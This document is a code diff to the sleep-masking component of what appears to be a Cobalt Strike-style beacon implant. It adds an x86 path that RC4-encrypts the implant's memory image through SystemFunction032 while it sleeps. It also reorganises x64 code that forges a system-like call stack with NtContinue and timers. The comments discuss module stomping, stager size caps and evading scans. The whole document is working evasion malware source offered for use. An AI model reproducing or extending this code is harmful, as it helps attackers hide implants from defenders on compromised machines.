@@ -67,6 +67,10 @@ static BOOL g3_page_writable(void * p)
 	                       PAGE_EXECUTE_READWRITE | PAGE_EXECUTE_WRITECOPY)) != 0;
 }
 
+/* mask callback contract: runs between arming and waiting (i.e. after
+ * every window API is resolved, before any IAT dependence would matter) */
+typedef void (*G3_MASKFN)(void * ctx);
+
 typedef struct {
 	G3_BLOCK * blocks;
 	int nblocks;
@@ -210,6 +214,16 @@ static unsigned long long g3_chk(const unsigned char * p, unsigned long len)
 
 #endif /* G3_TRACE */
 
+#else /* !_M_X64: the trace layer is an x64 instrument; on x86 the same names do nothing */
+
+#define g3_log(msg, v) ((void)0)
+#define g3_log_n(a, b, c, d, e) ((void)0)
+#define g3_chk(p, l) 0ULL
+
+#endif /* _M_X64 */
+
+/* ================= the block list, the mask pass (both arches) ================= */
+
 /* Snapshot of the block list, taken before any region is touched: masking
  * .data corrupts gparms (which points into .data) and the heap_records
  * array (in .bss) mid-walk, so the walk itself must run off local copies. */
@@ -246,7 +260,7 @@ static int g3_snapshot_blocks(G3_BLOCK * out, int max, DWORD * text_span)
 		WORD optsz = *(WORD *)(pe + lfanew + 20);
 		DWORD secoff = lfanew + 24 + optsz;
 		WORD i;
-		sizeimg = *(DWORD *)(pe + lfanew + 24 + 0x38); /* PE32+ SizeOfImage */
+		sizeimg = *(DWORD *)(pe + lfanew + 24 + 0x38); /* SizeOfImage: optional-header offset 56, PE32 and PE32+ alike */
 		for (i = 0; i < nsec; i++) {
 			unsigned char * so = pe + secoff + (DWORD)i * 40;
 			if (memcmp(so, ".text", 5) == 0) {
@@ -339,6 +353,9 @@ static int g3_snapshot_blocks(G3_BLOCK * out, int max, DWORD * text_span)
 
 	return n;
 }
+
+#if defined(_M_X64)
+/* ================= x64: the spoofed call stack ================= */
 
 /* ---------------- static fake callstack (spoolsv waiting shape) ------- */
 
@@ -595,10 +612,6 @@ __declspec(noinline) static void * g3_child_sp(void)
 
 typedef void(WINAPI *G3_NTCONTINUE)(void *, unsigned char);
 
-/* mask callback contract: runs between arming and waiting (i.e. after
- * every window API is resolved, before any IAT dependence would matter) */
-typedef void (*G3_MASKFN)(void * ctx);
-
 /* the window: single function so ChildSP is taken in the frame that will
  * actually wait (bisect-C proved this position; taking it in a shallower
  * prepare-frame shifts the overwrite span onto live frames). */
@@ -767,7 +780,9 @@ done:
 	return ok;
 }
 
-/* ---------------- entry ---------------- */
+#endif /* _M_X64 */
+
+/* ================= the mask pass (both arches) ================= */
 
 static void g3_mask_all_cb(void * vctx)
 {
@@ -783,6 +798,15 @@ static void g3_mask_all_cb(void * vctx)
 		g3_log_n(&m->io, 'm', (unsigned int)i, g3_chk(m->blocks[i].ptr, m->blocks[i].len), 0);
 	}
 	g3_log_n(&m->io, 'x', 0, 0, 0);
+}
+
+#if defined(_M_X64)
+/* ---------------- x64 entry: the spoofed window ---------------- */
+
+/* the engine is ready, or made ready: what gen3_wait_pipe needs on this arch */
+static BOOL g3_engine_ready(void)
+{
+	return g_inited || g3_init();
 }
 
 BOOL gen3_sleep(DWORD time)
@@ -869,7 +893,9 @@ BOOL gen3_sleep(DWORD time)
 	return TRUE;
 }
 
-/* ---------------- Phase 2 wait-window ----------------
+#endif /* _M_X64 */
+
+/* ================= the pipe wait (both arches) =================
  *
  * The 4.5 wait-mask trampoline was never implemented here (INT3
  * placeholders, defused in round 16): the pipe/TCP channel waits ran
@@ -906,7 +932,7 @@ BOOL gen3_wait_pipe(HANDLE pipe)
 
 	if (gparms == NULL)
 		gargle_setup_parms(NULL, NULL, 0);
-	if (!g_inited && !g3_init())
+	if (!g3_engine_ready())
 		return FALSE;
 
 	w.pConnectNamedPipe = (BOOL (WINAPI *)(HANDLE, LPOVERLAPPED))
@@ -934,7 +960,7 @@ BOOL gen3_wait_pipe(HANDLE pipe)
 	for (i = 0; i < 16; i++)
 		mctx.key[i] = key[i];
 	mctx.fn = g_sf032;
-#if defined(G3_TRACE)
+#if defined(G3_TRACE) && defined(_M_X64)
 	mctx.io = g_io;
 #endif
 
@@ -956,6 +982,7 @@ BOOL gen3_wait_pipe(HANDLE pipe)
 	return FALSE;   /* caller takes the plan-B loop for error handling */
 }
 
+#if defined(_M_X64)
 /* snapshot accessor for the BOF-window engine (see sleepmask_bofwin.cpp):
  * the same block list gen3_sleep masks, plus the first .text section span
  * so the window can mask it separately. Runs before any region is touched. */
@@ -966,23 +993,98 @@ int g3_snapshot_for_bofwin(G3_HEADER_BLOCK * out, int max, DWORD * text_span)
 	return g3_snapshot_blocks((G3_BLOCK *)out, max, text_span);
 }
 
-#else /* !_M_X64: x86 gen3-1a REMOVED (round 23) - the slice compiles but the
-       * x86 sleeve has only ~2KB of margin and gen3-1a costs ~2.5KB (live:
-       * 249376 > cap 247840). The official sleepmask BOF crashes in WOW64
-       * (blob+0x3b), so x86 stays UNMASKED by design until the size budget
-       * is solved (candidate: drop spawn_x86 globals or trim gate wrappers
-       * on x86, or a dedicated x86-only minimal masker). */
+#else /* !_M_X64: x86 - the mask without the spoofed call stack.
+       *
+       * The x64 entry has two halves: the RC4 mask over the block list (both
+       * arches now) and the window the main thread waits in - timers driving
+       * NtContinue with forged CONTEXTs, which keeps the sleeping thread's
+       * stack showing a system call chain. The second half is x64 machinery
+       * (unwind-info frame sizes, register ROP); it was not ported. The
+       * window here is the one the x64 entry uses for short sleeps: the mask,
+       * a plain Sleep on this thread, the unmask. The stack while it waits is
+       * the beacon's own - in a module-stomped image its return addresses are
+       * inside a signed system DLL's mapping.
+       *
+       * Size: the first cut of this was taken out of x86 in round 23 for
+       * ~2.5 KB against a ~2 KB margin (the official x86 stager's stage
+       * buffer, 247840 bytes). That cap is gone - x86 stageless is delivered
+       * raw - and the official sleepmask BOF crashes in WOW64 (blob+0x3b), so
+       * this engine is the only mask x86 has. */
 
-BOOL gen3_wait_pipe(HANDLE pipe)
+static BOOL g3x_inited;
+
+static BOOL g3x_init(void)
 {
-	(void)pipe;
-	return FALSE;
+	g_sf032 = (G3_SF032)GetProcAddress(GetModuleHandleA("advapi32.dll"), "SystemFunction032");
+	return g_sf032 != NULL;
+}
+
+/* the engine is ready, or made ready: what gen3_wait_pipe needs on this arch */
+static BOOL g3_engine_ready(void)
+{
+	if (!g3x_inited)
+		g3x_inited = g3x_init();
+	return g3x_inited;
+}
+
+typedef void (WINAPI *G3X_SLEEP)(DWORD);
+
+/* the window, in one frame: between the mask and the return nothing is read
+ * from the image but this code - no static data, no import through the IAT
+ * (Sleep's address was resolved before the mask). */
+__declspec(noinline) static void g3x_window(DWORD time, G3X_SLEEP psleep, G3_MASKFN maskfn, void * ctx)
+{
+	maskfn(ctx);
+	psleep(time);
 }
 
 BOOL gen3_sleep(DWORD time)
 {
-	(void)time;
-	return FALSE;
+	unsigned char key[16];
+	G3_BLOCK blocks[G3_MAX_BLOCKS];
+	G3_MASKCTX mctx;
+	G3X_SLEEP psleep;
+	int nblocks;
+	int i;
+
+	/* gparms is set up lazily (the x64 entry says how) */
+	if (gparms == NULL)
+		gargle_setup_parms(NULL, NULL, 0);
+	if (!g3_engine_ready())
+		return FALSE;
+	psleep = (G3X_SLEEP)GetProcAddress(GetModuleHandleA("kernel32.dll"), "Sleep");
+	if (psleep == NULL)
+		return FALSE;
+
+	{
+		unsigned int * k = (unsigned int *)key;
+		for (i = 0; i < 4; i++)
+			k[i] = bigger_rand();
+	}
+
+	nblocks = g3_snapshot_blocks(blocks, G3_MAX_BLOCKS, NULL);
+	if (nblocks == 0)
+		return FALSE; /* nothing to mask: the caller's plain sleep is the same sleep */
+
+	mctx.blocks = blocks;
+	mctx.nblocks = nblocks;
+	for (i = 0; i < 16; i++)
+		mctx.key[i] = key[i];
+	mctx.fn = g_sf032;
+
+	g3x_window(time, psleep, g3_mask_all_cb, &mctx);
+
+	/* still masked here, as after the x64 window: fn from the pre-mask copy,
+	 * the block list and the key from this frame, no static data */
+	for (i = 0; i < nblocks; i++)
+		g3_rc4(mctx.fn, blocks[i].ptr, blocks[i].len, key, (unsigned int)i);
+
+	/* plaintext again */
+	for (i = 0; i < 16; i++)
+		key[i] = 0;
+	for (i = 0; i < (int)sizeof(mctx); i++)
+		((unsigned char *)&mctx)[i] = 0;
+	return TRUE;
 }
 
 BOOL g3_gate_frames(unsigned long long retaddr_out[4], unsigned long sizes_out[4])
